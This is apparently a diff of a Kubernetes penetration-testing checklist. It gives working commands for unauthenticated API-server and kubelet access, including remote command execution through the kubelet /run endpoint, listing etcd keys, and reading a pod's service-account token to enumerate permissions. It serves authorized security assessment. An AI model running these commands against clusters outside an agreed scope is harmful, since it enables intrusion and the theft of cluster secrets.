@@ -14,7 +14,7 @@ cloud behind them may be outside the scope: check each address first.
 From outside
 1. API server (6443, 443, 8443): curl -sk https://HOST:6443/version answers everybody, that is normal. Then
    /api/v1/namespaces and /api/v1/secrets?limit=1: a 403 that names system:anonymous is the healthy answer, a list is the bug.
-2. Kubelet (10250): curl -sk https://HOST:10250/pods without a token gives a PodList? Then commands run too:
+2. Kubelet (10250): curl -sk https://HOST:10250/pods without a token gives a PodList? Then commands mostly run too; one id, in one pod:
    curl -sk -X POST https://HOST:10250/run/NAMESPACE/POD/CONTAINER -d cmd=id   10255 is the old read-only port.
 3. etcd (2379): etcdctl --endpoints=http://HOST:2379 get / --prefix --keys-only --limit=5: all secrets lie in there.
 4. Dashboards (Kubernetes, Argo CD, Rancher, Grafana) without a login; kubeconfig files and tokens in repositories and
@@ -22,7 +22,7 @@ From outside
 5. SSRF in an app that runs in a cluster: the kubelet and the cloud's metadata are near (ssrf).
 
 With a token (in a pod: D=/var/run/secrets/kubernetes.io/serviceaccount; the files token, namespace, ca.crt)
-1. What may it do? kubectl auth can-i --list -n NAMESPACE. Without kubectl:
+1. Who am I: kubectl auth whoami. What may it do? kubectl auth can-i --list -n NAMESPACE (your own). Without kubectl:
    curl -s --cacert $D/ca.crt -H "Authorization: Bearer $(cat $D/token)" -H 'Content-Type: application/json' \
      https://$KUBERNETES_SERVICE_HOST:$KUBERNETES_SERVICE_PORT/apis/authorization.k8s.io/v1/selfsubjectrulesreviews \
      -d '{"apiVersion":"authorization.k8s.io/v1","kind":"SelfSubjectRulesReview","spec":{"namespace":"default"}}'
